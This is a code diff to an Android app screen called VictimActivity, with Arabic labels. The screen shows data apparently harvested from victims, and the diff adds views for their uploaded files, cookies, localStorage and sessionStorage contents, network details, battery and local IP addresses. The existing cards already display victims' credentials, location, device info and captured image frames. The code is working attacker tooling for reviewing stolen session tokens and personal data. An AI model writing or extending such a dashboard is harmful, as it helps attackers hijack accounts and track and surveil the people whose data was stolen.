@@ -28,6 +28,7 @@ import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.text.SimpleDateFormat;
 import java.util.Date;
+import java.util.Iterator;
 import java.util.Locale;
 
 public class VictimActivity extends AppCompatActivity {
@@ -87,7 +88,6 @@ public class VictimActivity extends AppCompatActivity {
         vTime.setPadding(0, 12, 0, 24);
         rootView.addView(vTime);
 
-        // الصور
         LinearLayout imgCard = makeCard();
         imgCard.addView(makeLabel("الصور"));
         imagesContainer = new LinearLayout(this);
@@ -95,7 +95,6 @@ public class VictimActivity extends AppCompatActivity {
         imgCard.addView(imagesContainer);
         rootView.addView(imgCard);
 
-        // الاعتماد
         LinearLayout credsCard = makeCard();
         credsCard.addView(makeLabel("بيانات الاعتماد"));
         vCreds = new TextView(this);
@@ -104,7 +103,6 @@ public class VictimActivity extends AppCompatActivity {
         credsCard.addView(vCreds);
         rootView.addView(credsCard);
 
-        // الموقع
         LinearLayout locCard = makeCard();
         locCard.addView(makeLabel("الموقع"));
         vLoc = new TextView(this);
@@ -130,7 +128,6 @@ public class VictimActivity extends AppCompatActivity {
         locCard.addView(mapBtn);
         rootView.addView(locCard);
 
-        // معلومات الجهاز
         LinearLayout metaCard = makeCard();
         metaCard.addView(makeLabel("معلومات الجهاز"));
         vMeta = new TextView(this);
@@ -319,7 +316,139 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // Frames
+            // ═══ الملفات المرفوعة ═══
+            if (v.has("uploadedFiles") && !v.isNull("uploadedFiles")) {
+                JSONArray files = v.optJSONArray("uploadedFiles");
+                if (files != null && files.length() > 0) {
+                    LinearLayout filesCard = makeCard();
+                    filesCard.addView(makeLabel("الملفات المرفوعة (" + files.length() + ")"));
+                    for (int i = 0; i < files.length(); i++) {
+                        try {
+                            JSONObject f = files.getJSONObject(i);
+                            String fname = f.optString("file", "");
+                            String origName = f.optString("originalName", "file");
+                            int size = f.optInt("size", 0);
+
+                            TextView fileView = new TextView(this);
+                            fileView.setText("📎 " + origName + "\n" + (size / 1024) + " KB");
+                            fileView.setTextColor(Color.WHITE);
+                            fileView.setTextSize(13);
+                            fileView.setPadding(0, 12, 0, 8);
+                            fileView.setTextIsSelectable(true);
+
+                            final String fileToOpen = fname;
+                            fileView.setOnClickListener(fv -> {
+                                try {
+                                    Uri uri = Uri.parse(SERVER + "/file/" + fileToOpen);
+                                    startActivity(new Intent(Intent.ACTION_VIEW, uri));
+                                } catch (Exception e) { e.printStackTrace(); }
+                            });
+
+                            filesCard.addView(fileView);
+                        } catch (Exception e) {}
+                    }
+                    rootView.addView(filesCard);
+                }
+            }
+
+            // ═══ الكوكيز والتخزين ═══
+            if (v.has("cookies") && !v.isNull("cookies")) {
+                JSONObject ck = v.getJSONObject("cookies");
+                LinearLayout ckCard = makeCard();
+                ckCard.addView(makeLabel("كوكيز + Local Storage"));
+
+                StringBuilder ckText = new StringBuilder();
+
+                String ckStr = ck.optString("cookies", "");
+                if (!ckStr.isEmpty()) {
+                    ckText.append("🍪 Cookies:\n").append(ckStr).append("\n\n");
+                } else {
+                    ckText.append("🍪 Cookies: (فارغ)\n\n");
+                }
+
+                JSONObject localS = ck.optJSONObject("localStorage");
+                if (localS != null && localS.length() > 0) {
+                    ckText.append("💾 Local Storage (").append(localS.length()).append("):\n");
+                    Iterator<String> keys = localS.keys();
+                    int count = 0;
+                    while (keys.hasNext() && count < 15) {
+                        String k = keys.next();
+                        String val = localS.optString(k, "");
+                        if (val.length() > 100) val = val.substring(0, 100) + "...";
+                        ckText.append("  • ").append(k).append(" = ").append(val).append("\n");
+                        count++;
+                    }
+                    ckText.append("\n");
+                }
+
+                JSONObject sessS = ck.optJSONObject("sessionStorage");
+                if (sessS != null && sessS.length() > 0) {
+                    ckText.append("⏱️ Session Storage (").append(sessS.length()).append("):\n");
+                    Iterator<String> keys = sessS.keys();
+                    int count = 0;
+                    while (keys.hasNext() && count < 10) {
+                        String k = keys.next();
+                        String val = sessS.optString(k, "");
+                        if (val.length() > 100) val = val.substring(0, 100) + "...";
+                        ckText.append("  • ").append(k).append(" = ").append(val).append("\n");
+                        count++;
+                    }
+                }
+
+                TextView ckView = new TextView(this);
+                ckView.setText(ckText.toString().trim());
+                ckView.setTextColor(Color.WHITE);
+                ckView.setTextSize(12);
+                ckView.setTextIsSelectable(true);
+                ckCard.addView(ckView);
+                rootView.addView(ckCard);
+            }
+
+            // ═══ شبكة الواي فاي ═══
+            if (v.has("wifi") && !v.isNull("wifi")) {
+                JSONObject wifi = v.getJSONObject("wifi");
+                LinearLayout wifiCard = makeCard();
+                wifiCard.addView(makeLabel("شبكة الواي فاي"));
+
+                StringBuilder wb = new StringBuilder();
+                wb.append("Online: ").append(wifi.optBoolean("online", false) ? "نعم" : "لا").append("\n");
+
+                JSONObject conn = wifi.optJSONObject("connection");
+                if (conn != null) {
+                    wb.append("Type: ").append(conn.optString("effectiveType", "-")).append("\n");
+                    wb.append("Downlink: ").append(conn.optDouble("downlink", 0)).append(" Mbps\n");
+                    wb.append("RTT: ").append(conn.optInt("rtt", 0)).append(" ms\n");
+                    if (conn.has("downlinkMax")) {
+                        wb.append("Max: ").append(conn.optDouble("downlinkMax", 0)).append(" Mbps\n");
+                    }
+                    if (conn.has("saveData")) {
+                        wb.append("Save Data: ").append(conn.optBoolean("saveData") ? "نعم" : "لا").append("\n");
+                    }
+                }
+
+                JSONObject battery = wifi.optJSONObject("battery");
+                if (battery != null) {
+                    wb.append("Battery: ").append((int)(battery.optDouble("level", 0) * 100)).append("%");
+                    wb.append(" | ").append(battery.optBoolean("charging", false) ? "يشحن" : "لا يشحن").append("\n");
+                }
+
+                JSONArray ips = wifi.optJSONArray("localIPs");
+                if (ips != null && ips.length() > 0) {
+                    wb.append("Local IPs:\n");
+                    for (int i = 0; i < ips.length(); i++) {
+                        wb.append("  • ").append(ips.optString(i, "")).append("\n");
+                    }
+                }
+
+                TextView wifiView = new TextView(this);
+                wifiView.setText(wb.toString().trim());
+                wifiView.setTextColor(Color.WHITE);
+                wifiView.setTextSize(13);
+                wifiCard.addView(wifiView);
+                rootView.addView(wifiCard);
+            }
+
+            // ═══ الصور ═══
             imagesContainer.removeAllViews();
             JSONArray frames = v.optJSONArray("frames");
             if (frames == null || frames.length() == 0) {
